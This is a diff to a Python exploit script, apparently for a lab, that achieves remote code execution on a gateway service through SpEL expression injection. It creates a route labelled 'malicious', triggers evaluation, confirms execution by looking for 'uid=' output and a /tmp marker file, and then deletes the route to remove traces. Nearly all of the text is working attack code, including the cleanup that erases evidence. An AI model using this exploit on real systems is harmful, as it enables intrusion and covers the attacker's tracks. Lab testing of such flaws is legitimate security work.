@@ -73,7 +73,7 @@ def main():
                      "args": {"name": "X-Lab-Result", "value": spel_exec(command)}}],
     }
     evidence["payload"] = definition
-    row = add_route(route_id, definition, "create malicious route")
+    row, _ = add_route(route_id, definition, "create malicious route")
     evidence["create_status"] = row["status"]
 
     # 2) 라우트 갱신 → SpEL 평가
@@ -92,12 +92,13 @@ def main():
         L.log(f"라우트 조회 #{attempt}: HTTP {item['status']}")
         if item["filter"]:
             print("  " + item["filter"].replace("\\n", "\n  "))
-    executed = any(item["filter"] and "LAB-RCE-MARKER" in item["filter"] for item in outputs)
+    executed = any(item["filter"] and "uid=" in item["filter"] and "/tmp/lab-rce-marker" in item["filter"]
+                   for item in outputs)
     evidence["rce_confirmed"] = executed
     L.log(f"RCE 확인: {executed}")
 
     # 4) 흔적 제거: 라우트 삭제 후 갱신
-    row = delete_route(route_id, "delete malicious route")
+    row, _ = delete_route(route_id, "delete malicious route")
     evidence["delete_status"] = row["status"]
     refresh("refresh after delete")
 
